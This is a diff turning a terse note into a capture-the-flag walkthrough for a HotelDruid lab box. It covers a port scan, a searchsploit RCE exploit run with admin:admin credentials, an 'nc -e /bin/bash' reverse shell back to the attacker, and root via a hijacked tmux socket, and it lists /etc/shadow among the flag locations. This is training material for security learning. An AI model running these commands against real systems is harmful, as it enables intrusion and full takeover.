@@ -1,25 +1,101 @@
-DRUIDMUX FLAG(other, 2:system, env, root) IP:10.0.1.1
+Port Scanning
 
-# First Scan the ip address using nmap:
-$ sudo nmap -sS -Pn -p- -T4 10.0.1.1
-[sudo] password for darkglitch: 
-Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-15 15:18 +0800
-Stats: 0:04:33 elapsed; 0 hosts completed (1 up), 1 undergoing SYN Stealth Scan
-SYN Stealth Scan Timing: About 45.49% done; ETC: 15:28 (0:05:26 remaining)
-Nmap scan report for 10.0.1.1
-Host is up (0.24s latency).
-Not shown: 65534 closed tcp ports (reset)
-PORT   STATE SERVICE
-80/tcp open  http
+We begin our reconnaissance by performing a port scan using Rustscan to identify open ports on the target system.
 
+❯ rustscan -a 10.0.160.67
+.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.
+| {}  }| { } |{ {__ {_   _}{ {__  /  ___} / {} \ |  `| |
+| .-. \| {_} |.-._} } | |  .-._} }\     }/  /\  \| |\  |
+`-' `-'`-----'`----'  `-'  `----'  `---' `-'  `-'`-' `-'
+The Modern Day Port Scanner.
+________________________________________
+: http://discord.skerritt.blog           :
+: https://github.com/RustScan/RustScan :
+ --------------------------------------
+Nmap? More like slowmap.🐢
 
-# Then I tried to search the ip in the broswer and it returns a UI
-then it requires an authentication the credential is admin:admin just guessing
+<SNIP>
+Open 10.0.160.67:80
 
+After identifying the open ports, we use Nmap to gather more detailed information about the services and their versions running on these ports.
 
-# I saw this header and it uses an old version of technology
-Server: Apache/2.4.25 (Debian)
-X-Powered-By: PHP/5.6.38
-- So here I will gonna research it what kind of vulnerability it has.
-- Apache is have a risk for source code leak in php files (exposing db credentials) or SSRF, RCE, and root escalation.
-- PHP is vulnerable to RCE and DoS
+nmap -p80 -sCV -n -Pn -v 10.0.160.67 -oN scan
+<SNIP>
+Nmap scan report for 10.0.160.67
+Host is up (0.15s latency).
+
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.25 ((Debian))
+|_http-title: Site doesn't have a title (text/html).
+| http-methods: 
+|_  Supported Methods: POST OPTIONS HEAD GET
+|_http-server-header: Apache/2.4.25 (Debian)
+
+Nmap command options explained:
+
+    -p <ports>: scan only a specific port.
+    -sCV: combines the options -sC and -sV.
+    -sC: equivalent to --script=default.
+    -sV: Probe open ports to determine service/version info.
+    -n: Never do DNS resolution.
+    -vvv: Increase verbosity level.
+    -oN <file>: Output scan in normal format.
+
+The scan reveals a web server running on port 80. Let's investigate the website's content using a web browser: image?url=https%3A%2F%2F3863537643- files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x- prod.appspot.com%2Fo%2Fspaces%252FDdYSqYDpT0Aiur7jvsM1%252Fuploads%252Fzy9YaWulZOUJaWg6jH6W %252FPasted%2520image%252020240815165652.png%3Falt%3Dmedia%26token%3D11c00c92-2992-48cd- ae4d-d8a2464e8c63&width=768&dpr=4&quality=100&sign=6ebe01c7&sv=1
+Gaining Initial Access
+
+Using searchsploit, we discover several exploits for this software. One of them allows for remote command execution: image?url=https%3A%2F%2F3863537643- files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x- prod.appspot.com%2Fo%2Fspaces%252FDdYSqYDpT0Aiur7jvsM1%252Fuploads%252FzBTVihzyaDLMUq8hmmUH %252FPasted%2520image%252020240815165844.png%3Falt%3Dmedia%26token%3De999d6cf-3f6c-4b19- bff6-f58cf0b742cc&width=768&dpr=4&quality=100&sign=61ed805&sv=1
+
+Let's copy this exploit to our current directory:
+
+❯ searchsploit -m 50754
+
+Now, we'll execute the exploit using default credentials:
+
+❯ python3 50754.py -t http://10.0.160.67/hoteldruid/ -u admin -p admin
+
+After successful execution, we gain the ability to run commands on the target system: image?url=https%3A%2F%2F3863537643- files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x- prod.appspot.com%2Fo%2Fspaces%252FDdYSqYDpT0Aiur7jvsM1%252Fuploads%252FABgkUoP5uAxvWy1UMI9s %252FPasted%2520image%252020240815170140.png%3Falt%3Dmedia%26token%3Da8f34fb0-ebf0-41c3- a6df-77572717d235&width=400&dpr=2&quality=100&sign=b4f11b7&sv=1
+
+To improve our access, let's obtain a reverse shell. First, set up a listener using netcat:
+
+❯ nc -nlvp 443
+listening on [any] 443 ...
+
+Then, execute the following command on the target to establish a reverse shell connection nc -e /bin/bash <your IP> <your PORT> like this: image?url=https%3A%2F%2F3863537643- files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x- prod.appspot.com%2Fo%2Fspaces%252FDdYSqYDpT0Aiur7jvsM1%252Fuploads%252F9ZVsdl3fKwf5pf0blucf %252FPasted%2520image%252020240815170358.png%3Falt%3Dmedia%26token%3D8ffb6deb-241a-45f7- 8e4b-ee40b2341cca&width=400&dpr=2&quality=100&sign=84a29bfd&sv=1
+
+You should receive a connection immediately: image?url=https%3A%2F%2F3863537643- files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x- prod.appspot.com%2Fo%2Fspaces%252FDdYSqYDpT0Aiur7jvsM1%252Fuploads%252FK2BhWlDa6er0KpSNRRob %252FPasted%2520image%252020240815170415.png%3Falt%3Dmedia%26token%3D42d49dd7-33c9-4a2d- 890e-ad82928ae555&width=400&dpr=2&quality=100&sign=5fc6b659&sv=1
+
+To upgrade this basic shell to a fully interactive terminal, follow these steps:
+
+    Execute: script /dev/null -qc bash
+    Press CTRL + Z
+    Run: stty raw -echo;fg
+    Finally, execute: reset xterm and press Enter image?url=https%3A%2F%2F3863537643- files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x- prod.appspot.com%2Fo%2Fspaces%252FDdYSqYDpT0Aiur7jvsM1%252Fuploads%252FxSlQdmzHBjBVztfAGv2c %252FPasted%2520image%252020240815170452.png%3Falt%3Dmedia%26token%3Dd6e1337b-44cd-4906- a7a8-c2a86032675f&width=400&dpr=2&quality=100&sign=8ac072b2&sv=1
+
+Privilege escalation
+
+List the running processes with the command ps -feaw: image?url=https%3A%2F%2F3863537643- files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x- prod.appspot.com%2Fo%2Fspaces%252FDdYSqYDpT0Aiur7jvsM1%252Fuploads%252FxHIWKd14nuCY25zf32BD %252FPasted%2520image%252020240815171441.png%3Falt%3Dmedia%26token%3Dbefae16e-4dd6-4c73- 914c-73843b001f6d&width=768&dpr=4&quality=100&sign=2915c55a&sv=1
+
+We notice that root is executing tmux with the following command: tmux -S /tmp/shareds new -d -s shared /bin/bash -l Let's break down this command:
+
+    tmux: The base command to start tmux.
+    -S /tmp/shareds: Specifies the socket location. In this case, it uses a custom socket in /tmp/shareds instead of the default socket.
+    new: Indicates that a new session will be created.
+    -d: This option starts the new session in "detached" mode. This means the session is created but you're not immediately attached to it.
+    -s shared: Assigns a name to the session. In this case, the session will be called "shared".
+    /bin/bash -l: This is the command that will run in the new session. In this case, it starts a bash shell with the -l option, which makes it behave like a login shell.
+
+We can exploit this configuration to escalate our privileges. For more information on this technique, refer to the [HackTricks resource on tmux session hijacking] (https://book.hacktricks.xyz/linux-hardening/privilege-escalation#tmux-sessions-hijacking). To gain root access, simply create a new session using the socket utilized by root:
+
+tmux -S /tmp/shareds
+
+And voila! We now have root privileges: image?url=https%3A%2F%2F3863537643- files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x- prod.appspot.com%2Fo%2Fspaces%252FDdYSqYDpT0Aiur7jvsM1%252Fuploads%252Fng8PExCE36QdTDS9AOvZ %252FPasted%2520image%252020240815171605.png%3Falt%3Dmedia%26token%3D415fcff6-c90c-4d72- 9725-3b5ad06459e5&width=400&dpr=2&quality=100&sign=42c1ab13&sv=1
+Flag Locations
+
+The flags can be found in the following locations:
+
+    /root
+    /etc/passwd
+    /etc/shadow
+    /proc/1/environ
+    http://druidmux/ETSCTF.html
